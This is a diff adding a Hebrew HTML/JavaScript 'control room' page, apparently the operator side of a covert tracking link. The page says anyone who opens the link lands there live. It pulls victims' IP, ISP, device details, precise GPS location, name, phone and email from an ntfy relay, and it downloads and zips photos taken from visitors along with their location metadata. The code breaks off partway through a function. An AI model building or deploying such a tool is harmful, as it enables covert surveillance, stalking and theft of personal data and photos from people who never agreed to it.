@@ -1,0 +1,856 @@
+<!doctype html>
+<html lang="he" dir="rtl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<meta name="theme-color" content="#050608">
+<meta name="robots" content="noindex,nofollow">
+<meta name="robots" content="noindex,nofollow">
+<title>חדר בקרה</title>
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Crect width='32' height='32' rx='7' fill='%23050608'/%3E%3Ccircle cx='16' cy='16' r='6' fill='%23b8ff38'/%3E%3C/svg%3E">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Heebo:wght@300;400;500;700;800&display=swap" rel="stylesheet">
+<style>
+  :root{
+    --bg:#050608; --ink:#eef1f3; --dim:#6b717a; --line:rgba(255,255,255,.07);
+    --acc:#b8ff38; --alarm:#ff4a3d; --card:#0a0c0f;
+    --mono:ui-monospace,SFMono-Regular,"SF Mono",Menlo,Consolas,monospace;
+  }
+  *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+  [hidden]{display:none!important}
+  html,body{margin:0;background:var(--bg)}
+  body{color:var(--ink);font-family:'Heebo',system-ui,-apple-system,'Segoe UI',sans-serif;min-height:100svh;-webkit-text-size-adjust:100%;
+    background-image:radial-gradient(700px 320px at 50% -10%,rgba(184,255,56,.07),transparent 70%)}
+  main{max-width:620px;margin:0 auto;padding:0 18px 60px}
+
+  .top{display:flex;align-items:center;gap:10px;padding:max(16px,env(safe-area-inset-top)) 0 0;font-family:var(--mono);font-size:11px;letter-spacing:.16em;color:var(--dim)}
+  .dot{width:6px;height:6px;border-radius:50%;background:var(--acc);box-shadow:0 0 0 0 rgba(184,255,56,.5);animation:pulse 2s infinite;flex:none}
+  .dot.off{background:var(--alarm);animation:none}
+  @keyframes pulse{0%{box-shadow:0 0 0 0 rgba(184,255,56,.5)}70%{box-shadow:0 0 0 6px rgba(184,255,56,0)}100%{box-shadow:0 0 0 0 rgba(184,255,56,0)}}
+  .top .sep{flex:1}
+
+  h1{font-size:27px;font-weight:800;letter-spacing:-.02em;margin:14px 0 0}
+  h1 span{color:var(--acc)}
+  .sub{color:#7d838d;font-size:13px;margin-top:5px}
+
+  .stats{display:flex;gap:8px;margin-top:18px}
+  .stat{flex:1;border:1px solid var(--line);border-radius:11px;padding:9px 11px;background:linear-gradient(180deg,#0c0e12,#080a0c)}
+  .stat b{display:block;font-family:var(--mono);font-size:21px;font-weight:500;font-variant-numeric:tabular-nums;color:var(--ink)}
+  .stat span{font-size:11px;color:#666c75}
+  .stat.hot b{color:var(--acc)}
+
+  .feed{margin-top:16px;display:flex;flex-direction:column;gap:10px}
+
+  .hit{border:1px solid var(--line);border-radius:14px;background:var(--card);overflow:hidden;animation:in .4s cubic-bezier(.2,.7,.2,1) both}
+  .hit.new{box-shadow:0 0 0 1px rgba(184,255,56,.35),0 0 26px -8px rgba(184,255,56,.35)}
+  .hit.test{border-style:dashed}
+  @keyframes in{from{opacity:0;transform:translateY(10px)}to{opacity:1;transform:none}}
+  .hit .h{display:flex;align-items:center;gap:8px;padding:10px 13px;border-bottom:1px solid var(--line);font-family:var(--mono);font-size:11px;color:var(--dim);letter-spacing:.05em}
+  .hit .h b{color:var(--ink);font-weight:500}
+  .hit .h .t{font-variant-numeric:tabular-nums}
+  .hit .h .ago{font-variant-numeric:tabular-nums}
+  .hit .h .badge{font-size:9px;letter-spacing:.14em;border:1px solid rgba(255,74,61,.4);color:var(--alarm);border-radius:4px;padding:1px 5px}
+  .hit .h .badge.list{border-color:rgba(184,255,56,.4);color:var(--acc)}
+  .hit .b{padding:11px 13px 13px}
+  .d1{font-size:15.5px;font-weight:700;letter-spacing:-.01em}
+  .d2{font-size:12px;color:#8b919a;margin-top:3px}
+  .meta{display:flex;flex-wrap:wrap;gap:5px;margin-top:9px}
+  .chip{font-family:var(--mono);font-size:10.5px;color:#9aa1a9;border:1px solid var(--line);border-radius:5px;padding:2.5px 6px;direction:ltr;unicode-bidi:plaintext;max-width:100%;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+  .chip.acc{color:var(--acc);border-color:rgba(184,255,56,.3)}
+  .chip.alm{color:var(--alarm);border-color:rgba(255,74,61,.3)}
+
+  .idbox{margin-top:11px;border:1px solid rgba(184,255,56,.32);border-radius:10px;background:rgba(184,255,56,.045);padding:9px 11px}
+  .idbox .lbl{font-family:var(--mono);font-size:9px;letter-spacing:.2em;color:var(--acc);margin-bottom:6px}
+  .idline{display:flex;gap:9px;font-family:var(--mono);font-size:12.5px;padding:2px 0}
+  .idline span:first-child{width:44px;color:#5f656e;font-size:9.5px;letter-spacing:.12em;padding-top:3px;flex:none}
+  .idline span:last-child{flex:1;unicode-bidi:plaintext;word-break:break-all;direction:ltr;text-align:left}
+  .acts{display:flex;gap:6px;margin-top:9px;flex-wrap:wrap}
+  .act{font-family:inherit;font-size:12px;font-weight:600;color:var(--ink);background:#12151a;border:1px solid #23272e;border-radius:7px;padding:6px 11px;text-decoration:none;cursor:pointer}
+  .act:active{background:#181c22}
+  .act.acc{background:rgba(184,255,56,.12);border-color:rgba(184,255,56,.4);color:var(--acc)}
+
+  .allf{margin-top:10px;border-top:1px dashed rgba(255,255,255,.09);padding-top:8px}
+  .allf summary{cursor:pointer;font-family:var(--mono);font-size:9.5px;letter-spacing:.16em;color:var(--dim);list-style:none}
+  .allf summary::-webkit-details-marker{display:none}
+  .allf summary b{color:var(--acc);font-weight:500}
+  .fgrid{display:grid;grid-template-columns:auto 1fr;gap:3px 10px;margin-top:8px;font-size:11px}
+  .fl{display:contents}
+  .fl span:first-child{font-family:var(--mono);font-size:8.5px;letter-spacing:.12em;color:#5f656e;padding-top:2px;white-space:nowrap}
+  .fl span:last-child{color:#c4c9cf;word-break:break-all;unicode-bidi:plaintext;text-align:left;direction:ltr}
+
+  .mapwrap{margin-top:10px;height:140px;border-radius:10px;overflow:hidden;position:relative;border:1px solid var(--line);background:#0b0d10;display:none}
+  .mapwrap.on{display:block}
+  .tiles{position:absolute;width:768px;height:768px}
+  .tiles img{position:absolute;width:256px;height:256px;display:block;filter:brightness(.9) contrast(1.08)}
+  .pin{position:absolute;left:50%;top:50%;width:12px;height:12px;margin:-6px 0 0 -6px;border-radius:50%;background:var(--acc);box-shadow:0 0 0 5px rgba(184,255,56,.18),0 0 0 1px rgba(0,0,0,.6)}
+  .attrib{position:absolute;left:5px;bottom:3px;font-size:8px;color:#9aa0a8;background:rgba(5,6,8,.6);padding:1px 4px;border-radius:3px;direction:ltr}
+
+  /* photos */
+  .gal{margin-top:11px;border-top:1px dashed rgba(255,255,255,.09);padding-top:10px}
+  .galh{display:flex;align-items:center;gap:8px;font-family:var(--mono);font-size:9px;letter-spacing:.18em;color:var(--dim);flex-wrap:wrap}
+  .galh b{color:var(--acc);font-weight:500}
+  .galh .act{margin-right:auto;font-size:11px;padding:4px 9px}
+  .phg{display:grid;grid-template-columns:repeat(3,1fr);gap:4px;margin-top:8px}
+  .ph{position:relative;aspect-ratio:1;border-radius:7px;overflow:hidden;background:#0d1014;cursor:pointer}
+  .ph img{width:100%;height:100%;object-fit:cover;display:block}
+  .ph .pb{position:absolute;left:3px;top:3px;font-family:var(--mono);font-size:8px;background:rgba(5,6,8,.76);color:var(--acc);border-radius:3px;padding:1px 4px}
+  .ph .pb.err{color:var(--alarm)}
+  .ph .pd{position:absolute;right:3px;bottom:3px;font-family:var(--mono);font-size:8px;background:rgba(5,6,8,.76);color:#cfd4da;border-radius:3px;padding:1px 4px;direction:ltr}
+  .ph .pdl{position:absolute;left:3px;bottom:3px;font-family:inherit;font-size:9px;font-weight:600;color:var(--ink);background:rgba(5,6,8,.8);border:1px solid rgba(255,255,255,.16);border-radius:4px;padding:1.5px 5px;text-decoration:none}
+  .ph .pl{position:absolute;inset:0;background:linear-gradient(110deg,transparent 30%,rgba(255,255,255,.09) 50%,transparent 70%);background-size:200% 100%;animation:shimmer 1.2s linear infinite}
+  .ph.dead{background:repeating-linear-gradient(45deg,#0b0d10,#0b0d10 7px,#0e1116 7px,#0e1116 14px);border:1px solid rgba(255,74,61,.14)}
+  .ph.dead img{display:none}
+  @keyframes shimmer{to{background-position:-200% 0}}
+
+  .lb{position:fixed;inset:0;z-index:60;background:rgba(3,4,6,.96);display:flex;flex-direction:column;padding:max(12px,env(safe-area-inset-top)) 12px max(12px,env(safe-area-inset-bottom))}
+  .lb .lbt{display:flex;align-items:center;gap:10px;font-family:var(--mono);font-size:10.5px;color:var(--dim);letter-spacing:.06em;direction:ltr}
+  .lb .lbt .x{margin-left:auto}
+  .lb .imgwrap{flex:1;display:flex;align-items:center;justify-content:center;min-height:0;padding:10px 0}
+  .lb .imgwrap img{max-width:100%;max-height:100%;object-fit:contain;border-radius:8px;border:1px solid var(--line)}
+  .lb .lbb{display:flex;gap:7px;align-items:center;flex-wrap:wrap;justify-content:center}
+
+  .empty{margin-top:34px;text-align:center;padding:36px 10px;border:1px dashed rgba(255,255,255,.1);border-radius:16px}
+  .radar{width:86px;height:86px;margin:0 auto 18px;border-radius:50%;border:1px solid rgba(184,255,56,.25);position:relative;overflow:hidden;background:radial-gradient(circle,rgba(184,255,56,.09),transparent 68%)}
+  .radar::before{content:"";position:absolute;inset:0;border-radius:50%;background:conic-gradient(from 0deg,rgba(184,255,56,.55),transparent 25%);animation:spin 2.6s linear infinite}
+  .radar::after{content:"";position:absolute;inset:26px;border-radius:50%;border:1px solid rgba(184,255,56,.18)}
+  @keyframes spin{to{transform:rotate(360deg)}}
+  .empty h3{margin:0;font-size:17px;font-weight:700}
+  .empty p{margin:7px 0 0;color:#7d838d;font-size:13px;line-height:1.6}
+
+  .tools{display:flex;gap:8px;margin-top:20px;align-items:center;flex-wrap:wrap}
+  .tools .note{font-size:11.5px;color:#565c65;flex:1;min-width:140px;line-height:1.5}
+  footer{margin-top:26px;padding-top:14px;border-top:1px solid var(--line);font-family:var(--mono);font-size:10.5px;color:#4d535b;direction:ltr;text-align:left;line-height:1.9}
+  footer a{color:#6b717a}
+  .flash{animation:flash .8s ease}
+  @keyframes flash{0%{background:rgba(184,255,56,.12)}100%{background:var(--card)}}
+  @media (prefers-reduced-motion:reduce){.radar::before{animation:none}.dot{animation:none}.hit{animation:none}}
+</style>
+</head>
+<body>
+<main>
+  <div class="top">
+    <span class="dot" id="dot"></span><span id="conn">CONNECTING</span>
+    <span class="sep"></span>
+    <a href="share.html" style="color:var(--acc);text-decoration:none;letter-spacing:.14em">SHARE</a>
+    <span id="clock">--:--:--</span>
+  </div>
+
+  <h1>חדר <span>בקרה</span></h1>
+  <div class="sub">כל מי שפותח את הקישור נופל כאן. חי.</div>
+
+  <div class="stats">
+    <div class="stat"><b id="s1">0</b><span>ביקורים</span></div>
+    <div class="stat"><b id="s2">0</b><span>מבקרים</span></div>
+    <div class="stat hot"><b id="s3">0</b><span>אנשי קשר</span></div>
+    <div class="stat hot"><b id="s4">0</b><span>תמונות</span></div>
+  </div>
+
+  <div class="feed" id="feed"></div>
+
+  <div class="empty" id="empty">
+    <div class="radar"></div>
+    <h3>ממתין לנשיכה</h3>
+    <p>ברגע שמישהו יפתח את הקישור, הוא יופיע כאן תוך שניות.<br>אפשר לבדוק שהכל עובד עם כפתור הבדיקה.</p>
+  </div>
+
+  <div class="tools">
+    <button class="act acc" id="test">שלח פגיעת בדיקה</button>
+    <button class="act" id="zipall">הורד את כל התמונות</button>
+    <span class="note" id="note">הבדיקה נשלחת מהמחשב שלך, עם סימון TEST. תמונות נשמרות בדפדפן הזה אוטומטית.</span>
+  </div>
+
+  <footer>
+    static page · relay ntfy.envs.net/sb-k7q2m9x4rt8wzp3n · no server<br>
+    messages are cached 12h on the relay · photos stay 3h unless this page is open to archive them
+  </footer>
+</main>
+
+<div class="lb" id="lb" hidden>
+  <div class="lbt"><span id="lbCap">—</span><button class="act x" id="lbX">✕</button></div>
+  <div class="imgwrap"><img id="lbImg" alt=""></div>
+  <div class="lbb">
+    <a class="act acc" id="lbDl" download>הורד</a>
+    <a class="act" id="lbMap" target="_blank" rel="noopener">פתח במפות</a>
+    <button class="act" id="lbPrev">→ הקודם</button>
+    <button class="act" id="lbNext">← הבא</button>
+  </div>
+</div>
+
+<script>
+(function(){
+  "use strict";
+  var $=function(s){return document.querySelector(s)};
+  var qs=new URLSearchParams(location.search);
+  var TOPIC=(function(){var q=new URLSearchParams(location.search);var t=q.get('topic')||q.get('ch');return (t&&/^[A-Za-z0-9_-]{4,40}$/.test(t))?t:'sb-k7q2m9x4rt8wzp3n';})();
+  var NTFY='https://ntfy.envs.net/'+TOPIC;
+  var hits=[];                          // ordered, newest first
+  var byId=Object.create(null);
+  var seen=Object.create(null);         // relay message ids already applied
+  var lastTime=0;                       // newest relay time applied, for cheap reconnects
+
+  /* clock */
+  setInterval(function(){
+    $('#clock').textContent=new Date().toLocaleTimeString('he-IL',{hour12:false});
+  },1000);
+
+  function esc(s){
+    return String(s==null?'':s).replace(/[&<>"']/g,function(c){
+      return {'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c];
+    });
+  }
+  function ago(ts){
+    var s=Math.max(0,Math.floor(Date.now()/1000-ts));
+    if(s<10)return 'עכשיו';
+    if(s<60)return 'לפני '+s+' שנ׳';
+    var m=Math.floor(s/60); if(m<60)return 'לפני '+m+' דק׳';
+    var h=Math.floor(m/60); if(h<24)return 'לפני '+h+' שע׳';
+    return 'לפני '+Math.floor(h/24)+' ימים';
+  }
+  function hhmm(ts){
+    return new Date(ts*1000).toLocaleTimeString('he-IL',{hour12:false});
+  }
+  function full(ts){
+    return new Date(ts*1000).toLocaleString('he-IL',{hour12:false,day:'2-digit',month:'2-digit',year:'numeric'});
+  }
+
+  function stat(){
+    var visits=0,contacts=0,photos=0;
+    hits.forEach(function(h){
+      visits+=Math.max(1,h.visits||1);
+      if(h.contact&&(h.contact.tel||h.contact.email||h.contact.name))contacts++;
+      photos+=(h.photos&&h.photos.length)||0;
+    });
+    $('#s1').textContent=visits;
+    $('#s2').textContent=hits.length;
+    $('#s3').textContent=contacts;
+    $('#s4').textContent=photos;
+  }
+
+  function chips(h){
+    var out=[];
+    if(h.battery)out.push('<span class="chip acc">'+esc(h.battery)+'</span>');
+    if(h.ip)out.push('<span class="chip">'+esc(h.ip)+'</span>');
+    if(h.isp)out.push('<span class="chip">'+esc(h.isp)+'</span>');
+    if(h.net)out.push('<span class="chip">'+esc(h.net)+'</span>');
+    if(h.screen)out.push('<span class="chip">'+esc(h.screen)+'</span>');
+    if(h.lang)out.push('<span class="chip">'+esc(h.lang)+'</span>');
+    if(h.geo)out.push('<span class="chip acc">±'+esc(h.geo.acc)+'m</span>');
+    return out.join('');
+  }
+
+  function identity(h){
+    if(!h.contact)return '';
+    var c=h.contact,rows='';
+    if(c.name)rows+='<div class="idline"><span>NAME</span><span>'+esc(c.name)+'</span></div>';
+    if(c.tel)rows+='<div class="idline"><span>PHONE</span><span>'+esc(c.tel)+'</span></div>';
+    if(c.email)rows+='<div class="idline"><span>EMAIL</span><span>'+esc(c.email)+'</span></div>';
+    if(!rows)return '';
+    var acts='';
+    if(c.tel){
+      var digits=String(c.tel).replace(/[^\d+]/g,'');
+      acts+='<a class="act acc" href="tel:'+esc(digits)+'">התקשר</a>';
+      acts+='<a class="act" target="_blank" rel="noopener" href="https://wa.me/'+esc(digits.replace(/^\+/,'').replace(/^0/,'972'))+'">וואטסאפ</a>';
+    }
+    if(c.email)acts+='<a class="act" href="mailto:'+esc(c.email)+'">מייל</a>';
+    return '<div class="idbox"><div class="lbl">IDENTITY CAPTURED</div>'+rows+'<div class="acts">'+acts+'</div></div>';
+  }
+
+  /* ---------- every captured field ---------- */
+  var LABELS={
+    from:'SOURCE',device:'DEVICE',os:'OS',browser:'BROWSER',screen:'SCREEN',dpr:'DPR',
+    gpu:'GPU',cores:'CPU',mem:'RAM',lang:'LANGUAGE',tz:'TIMEZONE',ip:'IP',city:'CITY',
+    country:'COUNTRY',isp:'ISP',net:'NETWORK',battery:'BATTERY',ua:'USER AGENT'
+  };
+
+  function fieldsBlock(h){
+    var rows=[];
+    function add(k,v){
+      if(v===undefined||v===null||v===''||v===false)return;
+      rows.push('<div class="fl"><span>'+esc(k)+'</span><span dir="ltr">'+esc(v)+'</span></div>');
+    }
+    add('ID',h.id);
+    add('FIRST SEEN',full(h.ts));
+    add('LAST SEEN',full(h.last||h.ts));
+    add('VISITS',h.visits);
+    Object.keys(LABELS).forEach(function(k){ add(LABELS[k],h[k]) });
+    var raw=h.raw||{};
+    Object.keys(raw).forEach(function(k){
+      if(LABELS[k]||k==='id'||k==='ts'||k==='visits'||k==='test'||k==='type')return;
+      var v=raw[k];
+      if(v===null||typeof v==='object')return;
+      add(k.toUpperCase(),v);
+    });
+    if(h.geo){
+      add('GEO',h.geo.lat.toFixed(5)+', '+h.geo.lon.toFixed(5));
+      add('ACCURACY',h.geo.acc!=null?h.geo.acc+' m':'');
+    }
+    if(h.contact){
+      add('NAME',h.contact.name);
+      add('PHONE',h.contact.tel);
+      add('EMAIL',h.contact.email);
+    }
+    if(!rows.length)return '';
+    return '<details class="allf"><summary>כל השדות <b>'+rows.length+'</b></summary><div class="fgrid">'+rows.join('')+
+      '</div><div class="acts"><button class="act" data-copy="'+esc(h.id)+'">העתק JSON</button></div></details>';
+  }
+
+  function copyHit(h){
+    var out={id:h.id,ts:h.ts,visits:h.visits,geo:h.geo||null,contact:h.contact||null,
+      photos:(h.photos||[]).map(function(p){return {u:p.u,n:p.n,size:p.size,date:p.date,lat:p.lat,lon:p.lon,cam:p.cam,w:p.w,h:p.h}})};
+    var raw=h.raw||{};
+    for(var k in raw)if(!(k in out))out[k]=raw[k];
+    var s=JSON.stringify(out,null,2);
+    function done(){note('ה-JSON של המבקר הועתק.')}
+    function fail(){
+      try{
+        var ta=document.createElement('textarea');ta.value=s;document.body.appendChild(ta);
+        ta.select();document.execCommand('copy');ta.remove();done();
+      }catch(e){note('ההעתקה נחסמה בדפדפן הזה.')}
+    }
+    if(navigator.clipboard&&navigator.clipboard.writeText)navigator.clipboard.writeText(s).then(done).catch(fail);
+    else fail();
+  }
+
+  /* ---------- photos ---------- */
+  var DB=null;
+  function idb(){
+    return new Promise(function(res,rej){
+      if(DB)return res(DB);
+      var r,done=false,to=null;
+      function ok(db){if(done)return;done=true;clearTimeout(to);DB=db;res(db)}
+      function bad(e){if(done)return;done=true;clearTimeout(to);rej(e||new Error('idb'))}
+      to=setTimeout(function(){bad(new Error('idb timeout'))},4000);
+      try{r=indexedDB.open('sb-ops',2)}catch(e){return bad(e)}
+      r.onupgradeneeded=function(){
+        var db=r.result;
+        if(!db.objectStoreNames.contains('photos'))db.createObjectStore('photos',{keyPath:'u'});
+        if(!db.objectStoreNames.contains('hits'))db.createObjectStore('hits',{keyPath:'id'});
+      };
+      r.onsuccess=function(){ok(r.result)};
+      r.onerror=function(){bad(r.error)};
+      r.onblocked=function(){bad(new Error('idb blocked'))};
+    });
+  }
+  function dbPut(rec){idb().then(function(db){db.transaction('photos','readwrite').objectStore('photos').put(rec)}).catch(function(){})}
+  function dbAll(){return idb().then(function(db){return new Promise(function(res,rej){var q=db.transaction('photos').objectStore('photos').getAll();q.onsuccess=function(){res(q.result||[])};q.onerror=function(){rej(q.error)}})})}
+
+  var HKEYS=['device','os','browser','screen','dpr','gpu','cores','mem','lang','tz','ua','from','ip','city','country','isp','net','battery'];
+  function dbPutHit(h){
+    var rec={id:h.id,ts:h.ts,last:h.last||h.ts,visits:h.visits||1,test:!!h.test,raw:h.raw||{}};
+    HKEYS.forEach(function(k){if(h[k]!==undefined&&h[k]!==null&&h[k]!=='')rec[k]=h[k]});
+    if(h.geo)rec.geo=h.geo;
+    if(h.contact)rec.contact=h.contact;
+    idb().then(function(db){db.transaction('hits','readwrite').objectStore('hits').put(rec)}).catch(function(){});
+  }
+  function dbHits(){return idb().then(function(db){return new Promise(function(res,rej){var q=db.transaction('hits').objectStore('hits').getAll();q.onsuccess=function(){res(q.result||[])};q.onerror=function(){rej(q.error)}})})}
+
+  function safeUrl(u){u=String(u||'');return /^https?:\/\/[^\s"'<>]+$/.test(u)?u:''}
+  function safeName(n){return String(n||'').replace(/[^\w.\-]/g,'_').slice(0,80)||'photo.jpg'}
+
+  function addPhoto(h,p,ts){
+    if(!h.photos)h.photos=[];
+    var ex=null;
+    for(var i=0;i<h.photos.length;i++){if(h.photos[i].u===p.u){ex=h.photos[i];break}}
+    if(!ex){ex={u:p.u,n:safeName(p.n||('photo-'+Date.now()+'.jpg'))};h.photos.push(ex)}
+    ['n','size','date','lat','lon','cam','w','h'].forEach(function(k){
+      if(p[k]!==undefined&&p[k]!==null&&p[k]!=='')ex[k]=p[k];
+    });
+    ex._hit={device:h.device||'',os:h.os||'',br:h.browser||'',from:h.from||'',ts:h.ts||ts};
+    if(!ex._blob&&!ex._loading&&!ex._err)loadPhoto(ex,h.id);
+    return ex;
+  }
+
+  function loadPhoto(p,hid){
+    p._loading=true;
+    fetch(p.u,{cache:'force-cache'}).then(function(r){
+      if(!r.ok)throw 0;
+      return r.blob();
+    }).then(function(b){
+      p._blob=b;p._loading=false;p._err=0;p._tries=0;
+      p._thumb=URL.createObjectURL(b);
+      p._dl=URL.createObjectURL(b);
+      dbPut({u:p.u,n:p.n,size:p.size||b.size,date:p.date||'',lat:p.lat,lon:p.lon,cam:p.cam||'',hitId:hid,hit:p._hit,blob:b});
+      refresh(hid);
+    }).catch(function(){
+      p._loading=false;
+      p._tries=(p._tries||0)+1;
+      if(p._tries<=3){
+        /* transient relay throttling must not brand a photo as expired */
+        setTimeout(function(){if(!p._blob)loadPhoto(p,hid)},[2000,6000,12000][p._tries-1]);
+      }else{
+        p._err=1;refresh(hid);
+      }
+    });
+  }
+
+  function refresh(hid){
+    var h=byId[hid];
+    if(!h)return;
+    var old=document.querySelector('.hit[data-id="'+hid+'"]');
+    if(!old)return;
+    var nc=card(h);
+    nc.classList.add('flash');
+    old.replaceWith(nc);
+    stat();
+  }
+
+  function photoGrid(h){
+    if(!h.photos||!h.photos.length)return '';
+    var geo=0,dates=0;
+    var tiles=h.photos.map(function(p,i){
+      if(p.lat!=null)geo++;
+      if(p.date)dates++;
+      var src=p._thumb||p.u;
+      var dl=p._dl||p._thumb||p.u;
+      var tip=[p.date,p.cam,(p.lat!=null?p.lat.toFixed(4)+','+p.lon.toFixed(4):'')].filter(Boolean).join(' · ');
+      return '<div class="ph'+(p._err?' dead':'')+'" data-ph="'+i+'" title="'+esc(tip)+'"><img src="'+esc(src)+'" alt="'+esc(tip||'תמונה')+'" loading="lazy">'+
+        (p._err?'<span class="pb err">פג תוקף</span>':(p.lat!=null?'<span class="pb">GPS</span>':''))+
+        (p.date?'<span class="pd">'+esc(String(p.date).slice(2,10))+'</span>':'')+
+        (!p._thumb&&!p._err?'<span class="pl"></span>':'')+
+        '<a class="pdl" data-dl="'+i+'" href="'+esc(dl)+'" download="'+esc(safeName(p.n))+'" title="הורד תמונה">הורד</a>'+
+        '</div>';
+    }).join('');
+    var bits=[h.photos.length+' תמונות'];
+    if(geo)bits.push(geo+' עם GPS');
+    if(dates)bits.push(dates+' עם תאריך');
+    return '<div class="gal"><div class="galh"><b>'+esc(bits.join(' · '))+'</b>'+
+      '<button class="act" data-zip="'+esc(h.id)+'">הורד הכל</button></div><div class="phg">'+tiles+'</div></div>';
+  }
+
+  function saveBlob(blob,name){
+    var a=document.createElement('a');
+    a.href=URL.createObjectURL(blob);a.download=safeName(name);
+    document.body.appendChild(a);a.click();
+    setTimeout(function(){URL.revokeObjectURL(a.href);a.remove()},6000);
+  }
+  /* A cross-origin attachment URL ignores download="", which would navigate
+     the control room away to the image. Fetch the bytes and save a local blob. */
+  async function savePhoto(p,hid){
+    if(p._blob){saveBlob(p._blob,p.n);return}
+    note('מוריד תמונה…');
+    try{
+      var r=await fetch(p.u,{cache:'force-cache'});
+      if(!r.ok)throw 0;
+      var b=await r.blob();
+      p._blob=b;p._err=0;
+      p._thumb=p._thumb||URL.createObjectURL(b);
+      p._dl=URL.createObjectURL(b);
+      dbPut({u:p.u,n:p.n,size:p.size||b.size,date:p.date||'',lat:p.lat,lon:p.lon,cam:p.cam||'',hitId:hid||'',hit:p._hit,blob:b});
+      saveBlob(b,p.n);
+      note('התמונה נשמרה.');
+      if(hid)refresh(hid);
+    }catch(e){
+      note('התמונה לא ירדה. ייתכן שפג התוקף שלה בממסר.');
+    }
+  }
+
+  var LB={hit:null,i:0};
+  function openLb(hid,i){
+    var h=byId[hid];
+    if(!h||!h.photos||!h.photos[i])return;
+    LB={hit:h,i:i};
+    paintLb();
+    $('#lb').hidden=false;
+    document.body.style.overflow='hidden';
+  }
+  function paintLb(){
+    var h=LB.hit,p=h&&h.photos[LB.i];
+    if(!p)return;
+    $('#lbImg').src=p._thumb||p.u;
+    var bits=[(LB.i+1)+'/'+h.photos.length];
+    if(p.cam)bits.push(p.cam);
+    if(p.date)bits.push('צולם '+p.date);
+    if(p.lat!=null)bits.push(p.lat.toFixed(4)+', '+p.lon.toFixed(4));
+    if(p.w&&p.h)bits.push(p.w+'×'+p.h);
+    if(p.size)bits.push(Math.max(1,Math.round(p.size/1024))+'KB');
+    $('#lbCap').textContent=bits.join(' · ');
+    if(p._blob){
+      if(!p._dl)p._dl=URL.createObjectURL(p._blob);
+      $('#lbDl').href=p._dl;
+      $('#lbDl').setAttribute('download',safeName(p.n));
+    }else{
+      $('#lbDl').href=p.u;
+      $('#lbDl').setAttribute('download',safeName(p.n));
+    }
+    if(p.lat!=null){$('#lbMap').href='https://www.google.com/maps?q='+p.lat+','+p.lon;$('#lbMap').style.display=''}
+    else $('#lbMap').style.display='none';
+  }
+  function closeLb(){$('#lb').hidden=true;document.body.style.overflow='';LB={hit:null,i:0}}
+  function stepLb(d){
+    if(!LB.hit)return;
+    var n=LB.hit.photos.length;
+    LB.i=(LB.i+d+n)%n;
+    paintLb();
+  }
+
+  var CRCT=null;
+  function crc32(u8){
+    if(!CRCT){
+      CRCT=new Uint32Array(256);
+      for(var n=0;n<256;n++){var c=n;for(var k=0;k<8;k++)c=(c&1)?(0xEDB88320^(c>>>1)):(c>>>1);CRCT[n]=c>>>0}
+    }
+    var c=0xFFFFFFFF;
+    for(var i=0;i<u8.length;i++)c=CRCT[(c^u8[i])&0xFF]^(c>>>8);
+    return (c^0xFFFFFFFF)>>>0;
+  }
+  async function makeZip(files){
+    var enc=new TextEncoder(),chunks=[],central=[],offset=0,now=new Date();
+    var dTime=((now.getHours()<<11)|(now.getMinutes()<<5)|(now.getSeconds()>>1))&0xFFFF;
+    var dDate=(((now.getFullYear()-1980)<<9)|((now.getMonth()+1)<<5)|now.getDate())&0xFFFF;
+    for(var i=0;i<files.length;i++){
+      var f=files[i],name=enc.encode(f.name),data=new Uint8Array(await f.blob.arrayBuffer());
+      var crc=crc32(data);
+      var lh=new Uint8Array(30+name.length),dv=new DataView(lh.buffer);
+      dv.setUint32(0,0x04034b50,true);dv.setUint16(4,20,true);dv.setUint16(6,0x0800,true);dv.setUint16(8,0,true);
+      dv.setUint16(10,dTime,true);dv.setUint16(12,dDate,true);dv.setUint32(14,crc,true);
+      dv.setUint32(18,data.length,true);dv.setUint32(22,data.length,true);
+      dv.setUint16(26,name.length,true);dv.setUint16(28,0,true);
+      lh.set(name,30);
+      chunks.push(lh,data);
+      var cd=new Uint8Array(46+name.length),cv=new DataView(cd.buffer);
+      cv.setUint32(0,0x02014b50,true);cv.setUint16(4,20,true);cv.setUint16(6,20,true);cv.setUint16(8,0x0800,true);cv.setUint16(10,0,true);
+      cv.setUint16(12,dTime,true);cv.setUint16(14,dDate,true);cv.setUint32(16,crc,true);
+      cv.setUint32(20,data.length,true);cv.setUint32(24,data.length,true);
+      cv.setUint16(28,name.length,true);cv.setUint16(30,0,true);cv.setUint16(32,0,true);
+      cv.setUint16(34,0,true);cv.setUint16(36,0,true);cv.setUint32(38,0,true);cv.setUint32(42,offset,true);
+      cd.set(name,46);
+      central.push(cd);
+      offset+=lh.length+data.length;
+    }
+    var cdSize=0;central.forEach(function(c){cdSize+=c.length});
+    var eo=new Uint8Array(22),ev=new DataView(eo.buffer);
+    ev.setUint32(0,0x06054b50,true);ev.setUint16(8,files.length,true);ev.setUint16(10,files.length,true);
+    ev.setUint32(12,cdSize,true);ev.setUint32(16,offset,true);
+    return new Blob(chunks.concat(central,[eo]),{type:'application/zip'});
+  }
+  async function zipPhotos(list,name){
+    var need=list.filter(function(p){return p.u&&!p._blob&&!p._loading});
+    if(need.length){
+      note('מוריד '+need.length+' תמונות מהממסר לפני האריזה…');
+      for(var k=0;k<need.length;k++){
+        try{
+          var rr=await fetch(need[k].u);
+          if(rr.ok){need[k]._blob=await rr.blob();need[k]._thumb=need[k]._thumb||URL.createObjectURL(need[k]._blob)}
+        }catch(e){}
+      }
+    }
+    var files=list.filter(function(p){return p._blob}).map(function(p,i){
+      return {name:(i+1)+'-'+safeName(p.n),blob:p._blob};
+    });
+    if(!files.length){note('אין עדיין תמונות זמינות להורדה. נסה שוב בעוד רגע.');return}
+    var z=await makeZip(files);
+    var a=document.createElement('a');
+    a.href=URL.createObjectURL(z);a.download=name||'photos.zip';
+    document.body.appendChild(a);a.click();
+    setTimeout(function(){URL.revokeObjectURL(a.href);a.remove()},5000);
+  }
+
+  function hydrate(){
+    return Promise.all([dbHits().catch(function(){return []}),dbAll().catch(function(){return []})]).then(function(res){
+      var hrecs=res[0],precs=res[1];
